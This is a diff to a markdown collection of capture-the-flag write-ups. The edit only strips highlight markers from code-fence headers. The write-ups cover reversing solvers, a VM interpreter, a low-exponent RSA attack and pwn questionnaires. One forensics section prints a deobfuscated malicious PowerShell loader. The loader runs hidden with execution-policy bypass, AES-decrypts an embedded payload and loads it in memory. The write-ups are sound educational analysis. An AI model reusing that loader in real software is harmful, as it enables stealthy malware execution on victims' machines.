@@ -29,7 +29,7 @@ I used [angr](https://angr.io/) to get the input (you can refer to [this](https:
 
 Here is the Python script.
 
-```py title="solve/solver.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/solver.py" showLineNumbers{1} 
     import angr
 
     p = angr.Project('E:/Downloads/tablet')
@@ -64,7 +64,7 @@ We get another binary, and it's time to use [IDA Pro](https://hex-rays.com/ida-p
 
 Load the binary, we notice the function `func_flag`. Let's check that out!
 
-```c showLineNumbers{1} /apply/ /components/
+```c showLineNumbers{1} 
     fgets(s, 256, stdin);
     for ( i = 0; i <= 0x4C; ++i )
     s[i] ^= m1[i];
@@ -82,19 +82,19 @@ This is the main part of the function. Our input string s will be used to `XOR` 
 
 We also know that after the first `XOR`, `s` needs to be equal to `t` (which we can get from the memory, too). Then we can reverse `XOR` to find `s`, and the algorithm looks like this.
 
-```py showLineNumbers{1} /apply/ /components/
+```py showLineNumbers{1} 
     t[i] ^ m1[i] = s[i % 8]
 ```
 
 Since after the check, we continue to `XOR m2` with the modified `s` (which should be equal to `t` after the memcmp), we get the algorithm to print out our flag.
 
-```py showLineNumbers{1} /apply/ /components/
+```py showLineNumbers{1} 
     t[i] ^ m2[i] = flag[i]
 ```
 
 We can use this Python script to get the flag.
 
-```py title="solve/solver.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/solver.py" showLineNumbers{1} 
     m2 = [ 0x64, 0x1E, 0xF5, 0xE2, 0xC0, 0x97, 0x44, 0x1B, 0xF8, 0x5F,
     0xF9, 0xBE, 0x18, 0x5D, 0x48, 0x8E, 0x91, 0xE4, 0xF6, 0xF1,
     0x5C, 0x8D, 0x26, 0x9E, 0x2B, 0xA1, 0x02, 0xF7, 0xC6, 0xF7,
@@ -138,7 +138,7 @@ There will be 3 passwords for us to find, the first one is too obvious, the seco
 
 Here is the script for the last password.
 
-```py title="solve/solver.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/solver.py" showLineNumbers{1} 
     data = [0x47,0x7B,0x7A,0x61,0x77,0x52,0x7D,0x77,0x55,0x7A,0x7D,0x72,0x7F,0x32,0x32,0x32]
     key = 19
 
@@ -157,7 +157,7 @@ We are given a binary once again. Using [IDA Pro](https://hex-rays.com/ida-pro/)
 
 Here is the Python script.
 
-```py title="solve/solver.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/solver.py" showLineNumbers{1} 
     import angr
 
     p = angr.Project('E:/Downloads/cave')
@@ -182,7 +182,7 @@ We get a binary with a text file with no format. Analyze the binary using [IDA P
 
 Each instructions appear to be at every 6<sup>th</sup> index from 0. From that, I wrote an interpreter for the text file (that runs through the binary).
 
-```py title="solve/vm.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/vm.py" showLineNumbers{1} 
     from malduck import xor
 
     ls = ['vm_add', 'vm_addi','vm_sub','vm_subi','vm_mul','vm_muli', 'vm_div', 'vm_cmp','vm_jmp','vm_inv', 'vm_push', 'vm_pop','vm_mov','vm_nop','vm_exit', 'vm_print', 'vm_putc','vm_je','vm_jne','vm_jle', 'vm_jge', 'vm_xor','vm_store', 'vm_load','vm_input']
@@ -540,7 +540,7 @@ Use debuggers to read the memory at `[30]` then `XOR` with key `169`, we get the
 
 Then we reach the part that it prints out `Enter secret phrase`. For this part, the algorithm is `shuffle and XOR`, which can be solved by using debuggers to read the memory at `[92]`, `[148]` and `[248]`, then by the Python script below, we get the flag.
 
-```py title="solve/solver.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/solver.py" showLineNumbers{1} 
     from malduck import unhex
 
     key1 = unhex(b"13190F0A07001D0E16100C010B1F181408091C1A21042212051B1120060215170D1E2303")  #[148]
@@ -584,7 +584,7 @@ Since `e` is always `3`, we can use [Low public exponent RSA attack](https://cry
 
 Below is the implementation of the attack in Python.
 
-```py title="solve/solver.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/solver.py" showLineNumbers{1} 
     from Crypto.Util.number import long_to_bytes
     import gmpy2
 
@@ -645,7 +645,7 @@ We are given a binary, a C file and a netcat server to answer some questions.
 
 From the netcat, we are given some informations about the binary that we will going to work with.
 
-``` showLineNumbers{1} /apply/ /components/                                                                                              
+``` showLineNumbers{1}                                                                                               
     When compiling C/C++ source code in Linux, an ELF (Executable and Linkable Format) file is created.  
     The flags added when compiling can affect the binary in various ways, like the protections.          
     Another thing affected can be the architecture and the way it's linked.                              
@@ -717,7 +717,7 @@ We are able to answer some first questions using these informations.
 
 After answering these questions correctly, we are provided with more informations about the binary.
 
-``` showLineNumbers{1} /apply/ /components/
+``` showLineNumbers{1} 
     Great job so far! Now it's time to see some C code and a binary file.                                
                                                                                                         
     In the pwn_questionnaire.zip there are two files:                                                    
@@ -774,7 +774,7 @@ We are also able to answer some next questions using these informations.
 
 After answering these questions correctly, we are provided with MORE and MORE informations about the binary.
 
-``` showLineNumbers{1} /apply/ /components/
+``` showLineNumbers{1} 
     Excellent! Now it's time to talk about Buffer Overflows.                                             
                                                                                                         
     Buffer Overflow means there is a buffer of characters, integers or any other type of variables,      
@@ -828,7 +828,7 @@ We are given a binary, a C file and a netcat server to work with.
 
 Same with the above challenge, netcat tells us to fill in some questions.
 
-``` showLineNumbers{1} /apply/ /components/
+``` showLineNumbers{1} 
     Stack frame layout
 
     |      .      | <- Higher addresses
@@ -957,7 +957,7 @@ From the link attached to this challenge, we get an Onenote file named `relicmap
 
 I did some analysis on the file `topsecret-maps.one`, and there are only some PNGs inside it. In the `window.bat` file, we are given a Powershell Script. You can run it directly, but I choose to deobfuscate using Python to understand its flow.
 
-```py title="solve/deobf.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/deobf.py" showLineNumbers{1} 
     dict = """
     %eFlP%"ualBOGvshk=ws"
     %eFlP%"PxzdwcSExs= /"
@@ -1347,7 +1347,7 @@ I did some analysis on the file `topsecret-maps.one`, and there are only some PN
 
 Which, results in this script:
 
-```powershell showLineNumbers{1} /apply/ /components/
+```powershell showLineNumbers{1} 
     copy C:WindowsSystem32\WindowsPowerShell
     1.0powershell.exe /y execd exe -noprofile -windowstyle hidden -ep bypass -command $eIfqq = [System.IO.File]::('txeTllAdaeR'[-1..-11] -join '')('%~f0').Split([Environment]::NewLine);foreach ($YiLGW in $eIfqq) { if ($YiLGW.StartsWith(':: ')) {  $VuGcO = $YiLGW.Substring(3); break; }; };$uZOcm = [System.Convert]::('gnirtS46esaBmorF'[-1..-16] -join '')($VuGcO);$BacUA = New-Object System.Security.Cryptography.AesManaged;$BacUA.Mode = [System.Security.Cryptography.CipherMode]::CBC;$BacUA.Padding = [System.Security.Cryptography.PaddingMode]::PKCS7;$BacUA.Key = [System.Convert]::('gnirtS46esaBmorF'[-1..-16] -join '')('0xdfc6tTBkD+M0zxU7egGVErAsa/NtkVIHXeHDUiW20=');$BacUA.IV = [System.Convert]::('gnirtS46esaBmorF'[-1..-16] -join '')('2hn/J717js1MwdbbqMn7Lw==');$Nlgap = $BacUA.CreateDecryptor();$uZOcm = $Nlgap.TransformFinalBlock($uZOcm, 0, $uZOcm.Length);$Nlgap.Dispose();$BacUA.Dispose();$mNKMr = New-Object System.IO.MemoryStream(, $uZOcm);$bTMLk = New-Object System.IO.MemoryStream;$NVPbn = New-Object System.IO.Compression.GZipStream($mNKMr, [IO.Compression.CompressionMode]::Decompress);$NVPbn.CopyTo($bTMLk);$NVPbn.Dispose();$mNKMr.Dispose();$bTMLk.Dispose();$uZOcm = $bTMLk.ToArray();$gDBNO = [System.Reflection.Assembly]::('daoL'[-1..-4] -join '')($uZOcm);$PtfdQ = $gDBNO.EntryPoint;$PtfdQ.Invoke($null, (, [string[]] ('%*')))
 ```
@@ -1358,7 +1358,7 @@ Which, results in this script:
 
 We can use this Python script below to get the binary that I have stated in step 3 above.
 
-```py title="solve/decryptor.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/decryptor.py" showLineNumbers{1} 
     from Crypto.Cipher import AES
     from Crypto.Util.Padding import unpad
     import base64
@@ -1397,7 +1397,7 @@ We are given a website to work with. Initially, connection to the website would 
 
 I used this below Python script to automate the task.
 
-```py title="solve/solver.py" showLineNumbers{1} /apply/ /components/
+```py title="solve/solver.py" showLineNumbers{1} 
     import requests
 
     url = "http://64.227.41.83:30380/flag"
